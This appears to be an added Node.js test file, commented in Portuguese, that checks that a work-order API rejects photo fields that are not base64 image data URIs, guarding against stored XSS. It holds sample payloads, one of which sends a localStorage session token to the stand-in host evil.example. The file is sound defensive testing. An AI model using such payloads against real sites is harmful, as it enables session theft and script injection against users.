@@ -1,0 +1,84 @@
+// Fotos são exibidas em <img src="..."> e em onclick="verFoto('...')".
+// Uma "foto" que não seja data URI de imagem vira XSS armazenado no
+// navegador de quem abrir a O.S. — o servidor só aceita data:image/...;base64.
+const { test, describe, before, after } = require('node:test');
+const assert = require('node:assert/strict');
+const { temBanco, subirServidor, FOTO, GPS } = require('./helpers');
+const { fotoValida, fotosValidas } = require('../regras');
+
+const MALICIOSA = "x');fetch('//evil.example/'+localStorage.os_token);('";
+
+describe('fotoValida', () => {
+  test('aceita data URI de imagem em base64', () => {
+    assert.equal(fotoValida(FOTO), true);
+    assert.equal(fotoValida('data:image/png;base64,iVBORw0KGgo='), true);
+  });
+  test('recusa qualquer outra coisa', () => {
+    for (const v of [MALICIOSA, 'javascript:alert(1)', 'data:text/html;base64,PHNjcmlwdD4=',
+                     "data:image/jpeg;base64,AAAA');alert(1);//", 'https://x/y.jpg', 42, null]) {
+      assert.equal(fotoValida(v), false, String(v));
+    }
+  });
+  test('fotosValidas aceita vazio, uma ou várias', () => {
+    assert.equal(fotosValidas(undefined), true);
+    assert.equal(fotosValidas(null), true);
+    assert.equal(fotosValidas([]), true);
+    assert.equal(fotosValidas([FOTO, FOTO]), true);
+    assert.equal(fotosValidas([FOTO, MALICIOSA]), false);
+  });
+});
+
+describe('endpoints recusam foto que não é imagem', { skip: !temBanco && 'defina TEST_DATABASE_URL' }, () => {
+  let t, seinfra, equipe;
+
+  before(async () => {
+    t = await subirServidor();
+    seinfra = await t.criarUsuario('seinfra');
+    equipe = await t.criarUsuario('equipe', { empresa: 'Empresa A', equipe_nome: 'Equipe 1' });
+  });
+  after(async () => { if (t) await t.fechar(); });
+
+  test('abrir O.S. com foto de abertura maliciosa → 400', async () => {
+    const r = await t.api('POST', '/api/ordens', seinfra.token, { endereco: 'Rua B', fotoAbertura: [MALICIOSA] });
+    assert.equal(r.status, 400);
+    const r2 = await t.api('POST', '/api/ordens', seinfra.token, { endereco: 'Rua B', fotosPdf: [MALICIOSA] });
+    assert.equal(r2.status, 400);
+  });
+
+  test('abrir O.S. com foto válida continua funcionando', async () => {
+    const r = await t.api('POST', '/api/ordens', seinfra.token, { endereco: 'Rua B', fotoAbertura: [FOTO] });
+    assert.equal(r.status, 200);
+  });
+
+  test('importação em lote com foto maliciosa → 400', async () => {
+    const r = await t.api('POST', '/api/ordens/importar', seinfra.token, { ordens: [{ endereco: 'Rua C', fotoAbertura: MALICIOSA }] });
+    assert.equal(r.status, 400);
+  });
+
+  test('editar O.S. com foto maliciosa → 400', async () => {
+    const id = await t.criarOS({ status: 'aberta' });
+    const r = await t.api('PUT', `/api/ordens/${id}`, seinfra.token, { fotoAbertura: [MALICIOSA] });
+    assert.equal(r.status, 400);
+    const r2 = await t.api('PUT', `/api/ordens/${id}`, seinfra.token, { fotoConclusao: MALICIOSA });
+    assert.equal(r2.status, 400);
+  });
+
+  test('início, pausa e troca de foto em campo com foto maliciosa → 400', async () => {
+    const dir = await t.criarOS({ status: 'direcionada', empresa: 'Empresa A', equipe: 'Equipe 1' });
+    assert.equal((await t.api('POST', `/api/ordens/${dir}/registrar-inicio`, equipe.token, { foto: MALICIOSA, gps: GPS })).status, 400);
+    const exe = await t.criarOS({ status: 'em_execucao', empresa: 'Empresa A', equipe: 'Equipe 1' });
+    assert.equal((await t.api('POST', `/api/ordens/${exe}/pausar`, equipe.token, { foto: MALICIOSA, gps: GPS, motivo: 'chuva' })).status, 400);
+    assert.equal((await t.api('POST', `/api/ordens/${exe}/atualizar-foto`, equipe.token, { tipo: 'inicio', foto: MALICIOSA, gps: GPS })).status, 400);
+    assert.equal((await t.api('POST', `/api/ordens/${exe}/registrar-fim`, equipe.token, { foto: MALICIOSA, gps: GPS })).status, 400);
+    assert.equal((await t.lerOS(exe)).status, 'em_execucao');
+  });
+
+  test('fluxo de campo com fotos válidas continua funcionando', async () => {
+    const id = await t.criarOS({ status: 'direcionada', empresa: 'Empresa A', equipe: 'Equipe 1' });
+    assert.equal((await t.api('POST', `/api/ordens/${id}/registrar-inicio`, equipe.token, { foto: FOTO, gps: GPS })).status, 200);
+    assert.equal((await t.api('POST', `/api/ordens/${id}/pausar`, equipe.token, { foto: FOTO, gps: GPS, motivo: 'chuva' })).status, 200);
+    assert.equal((await t.api('POST', `/api/ordens/${id}/retomar`, equipe.token, { foto: FOTO, gps: GPS })).status, 200);
+    assert.equal((await t.api('POST', `/api/ordens/${id}/registrar-fim`, equipe.token, { foto: FOTO, gps: GPS })).status, 200);
+    assert.equal((await t.lerOS(id)).status, 'aguardando_gestor');
+  });
+});
